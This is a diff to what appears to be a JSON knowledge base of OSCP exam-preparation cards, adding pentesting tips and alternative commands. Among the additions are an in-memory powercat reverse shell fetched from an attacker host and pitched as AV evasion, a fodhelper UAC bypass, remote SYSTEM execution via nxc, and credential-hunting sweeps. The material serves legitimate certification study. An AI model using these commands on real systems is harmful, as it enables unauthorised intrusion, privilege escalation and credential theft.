@@ -168,7 +168,7 @@
   "kind": "reference",
   "objective": "Have a time plan before the clock starts, so each hour is spent on the highest-value remaining work instead of on the machine you are currently annoyed by.",
   "env": "either",
-  "interpretation": "Treat this as a budget, not a schedule. The parts that matter are the shape: scan everything first so no machine sits idle while you work another, do the AD set first, while your thinking is sharpest - it is the largest single block of points and the most chained, so it is the worst thing to start at hour eighteen, give each standalone a bounded slot, and reserve the last hours for revisiting stuck machines and verifying proofs. The verification reserve is not optional - finishing the hacking window with an unverified proof screenshot is how owned machines go uncredited. Rotation needs a written start time per machine, because the felt sense of 'nearly there' is unreliable at hour ten. Two cautions. The AD block assumes you are given starting credentials, which depends on your exam's scenario - read the exam brief rather than this card. And the hour figures are suggestions; the only fixed numbers are the hacking window and the separate reporting window, which you should confirm in the official exam guide and your control panel.\n\nTwo deadlines people get wrong. The hacking window is 23 hours 45 minutes, and the 24 hours for the report start at your SCHEDULED end time, not when you stop - finishing early buys you nothing. And the report archive must be uploaded within that window: a PDF named OSCP-OS-XXXXX-Exam-Report.pdf inside a .7z of the same name, no password, under 200 MB, with the MD5 checked after upload. The filenames are case-sensitive."
+  "interpretation": "Treat this as a budget, not a schedule. The parts that matter are the shape: scan everything first so no machine sits idle while you work another, do the AD set first, while your thinking is sharpest - it is the largest single block of points and the most chained, so it is the worst thing to start at hour eighteen, give each standalone a bounded slot, and reserve the last hours for revisiting stuck machines and verifying proofs. The verification reserve is not optional - finishing the hacking window with an unverified proof screenshot is how owned machines go uncredited. Rotation needs a written start time per machine, because the felt sense of 'nearly there' is unreliable at hour ten. Two cautions. The AD block assumes you are given starting credentials, which depends on your exam's scenario - read the exam brief rather than this card. And the hour figures are suggestions; the only fixed numbers are the hacking window and the separate reporting window, which you should confirm in the official exam guide and your control panel.\n\nTwo deadlines people get wrong. The hacking window is 23 hours 45 minutes, and the 24 hours for the report start at your SCHEDULED end time, not when you stop - finishing early buys you nothing. And the report archive must be uploaded within that window: a PDF named OSCP-OS-XXXXX-Exam-Report.pdf inside a .7z of the same name, no password, under 200 MB, with the MD5 checked after upload. The filenames are case-sensitive.\n\nWrite down why you stopped, not just what you ran. A service that produced nothing after its timebox is a result worth recording - it stops you working the same rabbit hole twice at hour sixteen, and it is the material the report needs anyway. A login wall with no credentials and default content only are the two commonest ones."
  },
  {
   "id": "v3-exam-3",
@@ -685,7 +685,7 @@
    }
   ],
   "expected": "Most ports reported open|filtered, with any genuinely open service named. This scan takes minutes, not seconds — that is normal and not a hang.",
-  "interpretation": "open|filtered is the default UDP answer and means nothing came back: it is inconclusive, not a finding, and it is why UDP scanning is slow to trust. Only a port nmap marks plainly \"open\", or one that returns a real response to a protocol probe, is worth acting on. SNMP on 161 with a guessable community string is the one UDP finding that regularly changes an OSCP box, so follow it up properly if it appears. Do not raise the rate to make this faster: UDP has no handshake, so dropped probes turn directly into missed services.\n\nPut this in the first batch, not in the fallback pile. Across the nine standalone machines in the OSCP A, B and C challenge labs, UDP 161 unlocked three - and on two of those the entire TCP surface was patched or filtered, so the box looked dead until the UDP scan ran.",
+  "interpretation": "open|filtered is the default UDP answer and means nothing came back: it is inconclusive, not a finding, and it is why UDP scanning is slow to trust. Only a port nmap marks plainly \"open\", or one that returns a real response to a protocol probe, is worth acting on. SNMP on 161 with a guessable community string is the one UDP finding that regularly changes an OSCP box, so follow it up properly if it appears. Do not raise the rate to make this faster: UDP has no handshake, so dropped probes turn directly into missed services.\n\nPut this in the first batch, not in the fallback pile. Across the nine standalone machines in the OSCP A, B and C challenge labs, UDP 161 unlocked three - and on two of those the entire TCP surface was patched or filtered, so the box looked dead until the UDP scan ran.\n\nRun the UDP sweep alongside the TCP scan rather than after it - it is slow and it is not competing for your attention. The mentor sessions use udpx as a fast first pass before nmap, but it is not packaged on this box, so nmap -sU --top-ports 20 in a second terminal is the version you have.",
   "decision": [
    {
     "set": "done_find",
@@ -1282,6 +1282,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "echo \"\" | nc -nvC $IP '<PORT>'",
+    "explanation": "-C sends CRLF, which is what makes a line-based service answer. A bare nc often looks dead against a protocol that wants a proper line ending"
+   },
    {
     "cmd": "searchsploit '<PRODUCT>' '<VERSION>'",
     "explanation": "The version you just read is a finding in its own right. Search it before working the service by hand, and read the result with searchsploit -x before you run anything"
@@ -7734,6 +7738,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "curl -s -H 'Host: does-not-exist.<DOMAIN>' http://$IP | wc -c",
+    "explanation": "Baseline the wildcard response size FIRST, then filter it with ffuf -fs. Without this every vhost looks like a hit"
+   },
+   {
     "cmd": "curl 'http://$IP/fetch?url=http://127.0.0.1:3306/'",
     "explanation": "SSRF to internal MySQL — may reveal version in error",
     "note": "MySQL speaks a binary protocol, so an HTTP fetch will not return usable data; the value is that the error or the banner fragment confirms something is listening."
@@ -12633,7 +12641,7 @@
    }
   ],
   "expected": "nc prints \"listening on [any] 443\" and then \"connect to [your IP] from (UNKNOWN) [target] <port>\" when the shell lands. You may get no prompt at all - press Enter and run id or whoami to confirm it is live before doing anything else.",
-  "interpretation": "Two things decide whether this works, and neither is the payload. The first is the port: 443 and 80 are chosen because outbound filtering on a target usually permits them, so a payload that never calls back on a high port is worth retrying on 443 before you change payload. Binding 443 locally needs root, and the command as written has no sudo, so \"Permission denied\" here is your own machine refusing, not the target. The second is the delivery channel. /dev/tcp is a bash feature, so the bash payload fails outright under dash or sh and must be wrapped in bash -c; through a web parameter the redirections and the ampersand need URL-encoding, and an unencoded one is the usual reason a known-good payload does nothing. The PowerShell one-liner is flagged by AMSI and Defender on most current Windows targets, and the symptom is silence rather than an error - base64-encoding it with -enc, or switching to a dropped binary, are the two ways out. A connection that arrives and dies instantly is a payload or architecture problem, not a filtering problem, and tells you to change payload rather than port. Once a shell lands, stabilise it before you explore: a raw shell dies to a stray Ctrl+C and you will not get a second one for free.\n\nIf the shell never comes back, change the port before you change the payload. Lab egress is an allowlist, not a blackhole: on one box 22, 53, 80, 443 and 3000 were permitted while 4444 and 8080 were dropped, which made a perfectly good payload look like a dead route. Catch on a port the target already talks on.\n\nThe moment any shell lands, read the flag and screenshot it before you explore. Shells die, and an unscreenshotted flag is an uncredited machine. The order is: cat the flag, screenshot it with hostname, whoami and the IP in the same frame, then stabilise the shell and start enumerating.",
+  "interpretation": "Two things decide whether this works, and neither is the payload. The first is the port: 443 and 80 are chosen because outbound filtering on a target usually permits them, so a payload that never calls back on a high port is worth retrying on 443 before you change payload. Binding 443 locally needs root, and the command as written has no sudo, so \"Permission denied\" here is your own machine refusing, not the target. The second is the delivery channel. /dev/tcp is a bash feature, so the bash payload fails outright under dash or sh and must be wrapped in bash -c; through a web parameter the redirections and the ampersand need URL-encoding, and an unencoded one is the usual reason a known-good payload does nothing. The PowerShell one-liner is flagged by AMSI and Defender on most current Windows targets, and the symptom is silence rather than an error - base64-encoding it with -enc, or switching to a dropped binary, are the two ways out. A connection that arrives and dies instantly is a payload or architecture problem, not a filtering problem, and tells you to change payload rather than port. Once a shell lands, stabilise it before you explore: a raw shell dies to a stray Ctrl+C and you will not get a second one for free.\n\nIf the shell never comes back, change the port before you change the payload. Lab egress is an allowlist, not a blackhole: on one box 22, 53, 80, 443 and 3000 were permitted while 4444 and 8080 were dropped, which made a perfectly good payload look like a dead route. Catch on a port the target already talks on.\n\nThe moment any shell lands, read the flag and screenshot it before you explore. Shells die, and an unscreenshotted flag is an uncredited machine. The order is: cat the flag, screenshot it with hostname, whoami and the IP in the same frame, then stabilise the shell and start enumerating.\n\nProve execution with a web shell before you reach for a reverse shell. A shell that will not come back leaves you unable to tell whether the exploit failed or the egress did; a web shell answers that in one request, and you can upgrade afterwards.",
   "decision": [
    {
     "set": "done_find",
@@ -12654,6 +12662,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "powershell -c \"irm -uri http://<KALI_IP>/powercat.ps1 | iex; powercat -c <KALI_IP> -p 4444 -e cmd.exe\"",
+    "explanation": "In-memory reverse shell: nothing is written to disk, which is what gets past most of the AV you will meet"
+   },
    {
     "cmd": "rlwrap nc -lvnp 443",
     "explanation": "The same listener wrapped in readline, so you get arrow keys and command history before you have a real TTY",
@@ -12847,7 +12859,7 @@
    }
   ],
   "expected": "gcc exits silently and leaves an executable, or prints errors naming the missing header or library. A Python exploit normally prints usage text when called with the wrong arguments, which is the cheapest way to learn what it actually expects.",
-  "interpretation": "Most published exploits fail for configuration reasons, not because the target is patched, so separate the two before you give up. The recurring causes, in rough order of frequency: a callback address still set to the author's own IP, a Python 2 script run under Python 3 (print statements and str-versus-bytes on sockets), a target path or endpoint that differs on this install, and a version check inside the script that refuses a banner it would actually work against. Compile errors about missing headers are a Kali problem you can fix; a binary that builds here and segfaults on the target is usually a glibc or architecture mismatch, and -static or compiling on a matching system is the answer. Read the whole file before running it: published PoCs include ones that are destructive, ones that are deliberately sabotaged, and ones that phone home. If an exploit compiles, runs cleanly, and the service does not fall over, that is a real result - the target is probably not vulnerable, and running three more copies of the same CVE is the classic way to lose an hour. The exam machines are built around slightly outdated software, so one carefully fixed exploit beats five fired blind.\n\nTwo things break a public exploit more often than the vulnerability being absent. HTTPS verification: add verify=False to the requests call, or the script dies before it reaches the target. And an \"index out of range\" is almost never the exploit failing - it is the parsing not matching the response, so print the response and fix the regex or the split rather than hunting for another PoC.\n\nWhen a memory-corruption exploit needs fixing, the return address is the part that is actually specific to your target: it has to exist in a module loaded on that host and that OS build, so an address lifted from the PoC author’s machine is the usual reason a correct exploit does nothing. Check the bad character list too, then the offsets, then the shellcode.",
+  "interpretation": "Most published exploits fail for configuration reasons, not because the target is patched, so separate the two before you give up. The recurring causes, in rough order of frequency: a callback address still set to the author's own IP, a Python 2 script run under Python 3 (print statements and str-versus-bytes on sockets), a target path or endpoint that differs on this install, and a version check inside the script that refuses a banner it would actually work against. Compile errors about missing headers are a Kali problem you can fix; a binary that builds here and segfaults on the target is usually a glibc or architecture mismatch, and -static or compiling on a matching system is the answer. Read the whole file before running it: published PoCs include ones that are destructive, ones that are deliberately sabotaged, and ones that phone home. If an exploit compiles, runs cleanly, and the service does not fall over, that is a real result - the target is probably not vulnerable, and running three more copies of the same CVE is the classic way to lose an hour. The exam machines are built around slightly outdated software, so one carefully fixed exploit beats five fired blind.\n\nTwo things break a public exploit more often than the vulnerability being absent. HTTPS verification: add verify=False to the requests call, or the script dies before it reaches the target. And an \"index out of range\" is almost never the exploit failing - it is the parsing not matching the response, so print the response and fix the regex or the split rather than hunting for another PoC.\n\nWhen a memory-corruption exploit needs fixing, the return address is the part that is actually specific to your target: it has to exist in a module loaded on that host and that OS build, so an address lifted from the PoC author’s machine is the usual reason a correct exploit does nothing. Check the bad character list too, then the offsets, then the shellcode.\n\nWhen a public Python exploit fails silently, put it through Burp: add proxies={'http':'http://127.0.0.1:8080','https':'http://127.0.0.1:8080'} to each requests call and you can see the request it actually sent and the response it actually got, which is usually a path or a token rather than the vulnerability being absent.",
   "decision": [
    {
     "set": "done_find",
@@ -13072,6 +13084,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "cat /etc/group; groups; id",
+    "explanation": "Group membership decides several privesc paths on its own - disk, adm, lxd, docker, shadow - and it is one line"
+   },
    {
     "cmd": "ip a; routel; ss -anp; cat /etc/fstab; lsblk; lsmod",
     "explanation": "Interfaces, routes, listening sockets, mounts and loaded modules - a second subnet here is a pivot"
@@ -16089,6 +16105,22 @@
   ],
   "alternatives": [
    {
+    "cmd": "Get-ChildItem C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
+    "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat,*.cmd -ErrorAction SilentlyContinue",
+    "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here"
+   },
+   {
+    "cmd": "Get-ChildItem -Path C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
+    "explanation": "Application local storage. Note-taking apps, mail clients and chat clients keep session files and SQLite databases with credentials in them"
+   },
+   {
+    "cmd": "type C:\\Users\\Public\\Scripts\\*.* ; Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat",
+    "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here"
+   },
+   {
     "cmd": "Get-ChildItem -Path C:\\Users\\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue",
     "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored"
    },
@@ -16212,6 +16244,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f && reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /ve /t REG_SZ /d \"powershell -e <B64>\" /f && start C:\\Windows\\System32\\fodhelper.exe",
+    "explanation": "fodhelper UAC bypass: a Medium-integrity administrator becomes High without a prompt. Delete the key afterwards"
+   },
    {
     "cmd": "whoami /groups | findstr /i \"medium\"",
     "explanation": "Check your integrity level - \"medium\" means UAC is restricting your admin token"
@@ -17149,7 +17185,7 @@
    }
   ],
   "expected": "Get-Service Spooler returns Running when the service is up. A successful Invoke-Nightmare creates the named local admin; net localgroup administrators then shows the new account, and runas gives you a shell as it.",
-  "interpretation": "Spooler must be running AND the build must be unpatched - the service being up on its own is not proof of exploitability, since the patch disables the vulnerable behaviour while leaving the service running. A failed exploit against a running spooler usually means it is patched, so treat that as a negative rather than retrying endlessly. The exploit script is a common AV target; a block is a tooling problem, not evidence of patching. Note that this adds a visible local admin account with a password you set, which is noisy and should be cleaned up; where the quieter DLL-as-SYSTEM variant is an option it leaves less behind. Confirm the new account really landed in Administrators before relying on it.",
+  "interpretation": "Spooler must be running AND the build must be unpatched - the service being up on its own is not proof of exploitability, since the patch disables the vulnerable behaviour while leaving the service running. A failed exploit against a running spooler usually means it is patched, so treat that as a negative rather than retrying endlessly. The exploit script is a common AV target; a block is a tooling problem, not evidence of patching. Note that this adds a visible local admin account with a password you set, which is noisy and should be cleaned up; where the quieter DLL-as-SYSTEM variant is an option it leaves less behind. Confirm the new account really landed in Administrators before relying on it.\n\nCheck the precondition before you fire the technique. Get-Service Spooler decides whether PrintSpoofer can work at all, and that one line saves running three potato variants that never had a chance.",
   "decision": [
    {
     "set": "done_find",
@@ -18968,6 +19004,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "nxc smb <SUBNET> -u '' -p '' --generate-hosts-file hosts",
+    "explanation": "Builds an /etc/hosts file from the domain itself. Kerberos needs names, not addresses, so do this before anything Kerberos-shaped"
+   },
+   {
     "cmd": "net user /domain; net group /domain; net user \"<USER>\" /domain",
     "explanation": "Domain users and groups with nothing uploaded. First thing to run from a Windows foothold - but net does not expand nested groups"
    },
@@ -19190,6 +19230,10 @@
   ],
   "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
   "alternatives": [
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
+    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot"
+   },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
     "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali"
@@ -21106,7 +21150,7 @@
    }
   ],
   "expected": "The spray prints a line per host with a plus marker, (Pwn3d!) or STATUS_LOGON_FAILURE. psexec prints its upload and service-creation steps and then a C:\\Windows\\system32> prompt where whoami returns nt authority\\system. evil-winrm drops you at a PS prompt in the user's own profile directory.",
-  "interpretation": "The methods are not interchangeable, and the difference is the access level you end up with. psexec and smbexec give SYSTEM; wmiexec, atexec and evil-winrm give the user's own context, which matters the moment you want to read another user's files or dump the SAM. All of psexec, wmiexec, smbexec and atexec need local admin on the target, because they write to ADMIN$ or IPC$ and create a service or a task - a valid non-admin credential will authenticate and then fail at execution, and that is a rights answer rather than a broken tool. evil-winrm is the exception that can work without admin. Work in roughly increasing order of noise - evil-winrm, then wmiexec, then smbexec, then psexec - because psexec's dropped binary is the most heavily signatured thing on this card. A credential that fails on every host right after you cracked it is usually a format problem: the wrong domain prefix, or a local account being presented as a domain one. Spray before you execute, and then stop at one working shell; running all seven methods against the same host is the time sink this card exists to prevent.\n\nUse hostnames, not IP addresses. An IP forces NTLM and your Kerberos ticket is simply ignored, which is why a pass-the-ticket or overpass-the-hash session that works by name fails by number - and the error tells you nothing useful. Add the host to /etc/hosts and use the name.",
+  "interpretation": "The methods are not interchangeable, and the difference is the access level you end up with. psexec and smbexec give SYSTEM; wmiexec, atexec and evil-winrm give the user's own context, which matters the moment you want to read another user's files or dump the SAM. All of psexec, wmiexec, smbexec and atexec need local admin on the target, because they write to ADMIN$ or IPC$ and create a service or a task - a valid non-admin credential will authenticate and then fail at execution, and that is a rights answer rather than a broken tool. evil-winrm is the exception that can work without admin. Work in roughly increasing order of noise - evil-winrm, then wmiexec, then smbexec, then psexec - because psexec's dropped binary is the most heavily signatured thing on this card. A credential that fails on every host right after you cracked it is usually a format problem: the wrong domain prefix, or a local account being presented as a domain one. Spray before you execute, and then stop at one working shell; running all seven methods against the same host is the time sink this card exists to prevent.\n\nUse hostnames, not IP addresses. An IP forces NTLM and your Kerberos ticket is simply ignored, which is why a pass-the-ticket or overpass-the-hash session that works by name fails by number - and the error tells you nothing useful. Add the host to /etc/hosts and use the name.\n\nThe double hop will catch you inside a WinRM session: your credential is not forwarded, so net group /domain and anything else that talks to the DC fails with access denied while the same command works locally. Run those from Kali with net rpc, or take an RDP session instead of WinRM.",
   "decision": [
    {
     "set": "done_find",
@@ -21127,6 +21171,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u administrator -p '<PASS>' --local-auth --exec-method smbexec -X 'whoami'",
+    "explanation": "Command execution as SYSTEM with a local admin credential. -X runs PowerShell; --exec-method picks the transport when the default is blocked"
+   },
    {
     "cmd": "winrs -r:<HOST> -u:<USER> -p:<PASS> \"cmd /c hostname & whoami\"",
     "explanation": "Built into Windows, no upload, no evil-winrm. Needs local admin or Remote Management Users"
@@ -21366,6 +21414,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "rustscan.exe -a <INTERNAL_IP> --ulimit 5000",
+    "explanation": "Port scanning from a Windows pivot without uploading nmap. Follow it with nmap -sCV through the tunnel for versions"
+   },
    {
     "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
     "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session"
@@ -25367,7 +25419,7 @@
    }
   ],
   "expected": "hashid2 prints the identified type, the hashcat mode and a suggested command; with -c it either prints the recovered plaintext or states that it was not cracked. hashcat --identify prints a list of candidate modes. The shape itself is the result: $6$... is sha512crypt, 32 hex is NTLM or MD5, user::DOMAIN:<challenge>:<blob> is NetNTLMv2, $krb5tgs$ / $krb5asrep$ are Kerberos.",
-  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.\n\nWork out the cost before you start. Keyspace is charset to the power of length; divide by the rate hashcat -b reports on your own hardware and you have the time estimate. A crack that will take a week is a decision, not a background task - note the hash and move on. For formats hashcat does not handle, John takes custom rules in /etc/john/john.conf under a [List.Rules:name] header, used with --rules=name.\n\nOne thing to check before the exam rather than during it: the rule every guide names, best64, is not in hashcat’s rules directory on this build - hashcat ships best66, and best64 sits under /usr/share/john/rules. Either works, but a command that names a file that is not there fails in a way that reads like the hash being wrong.",
+  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.\n\nWork out the cost before you start. Keyspace is charset to the power of length; divide by the rate hashcat -b reports on your own hardware and you have the time estimate. A crack that will take a week is a decision, not a background task - note the hash and move on. For formats hashcat does not handle, John takes custom rules in /etc/john/john.conf under a [List.Rules:name] header, used with --rules=name.\n\nOne thing to check before the exam rather than during it: the rule every guide names, best64, is not in hashcat’s rules directory on this build - hashcat ships best66, and best64 sits under /usr/share/john/rules. Either works, but a command that names a file that is not there fails in a way that reads like the hash being wrong.\n\nKeePass databases are worth the detour: keepass2john turns a .kdbx into a hash, hashcat -m 13400 cracks it against rockyou more often than you would expect, and the contents are usually credentials for everything else on the network. kpcli reads the database afterwards but is not installed here - the KeePassXC GUI or a Python reader does the same job.",
   "decision": [
    {
     "set": "done_find",
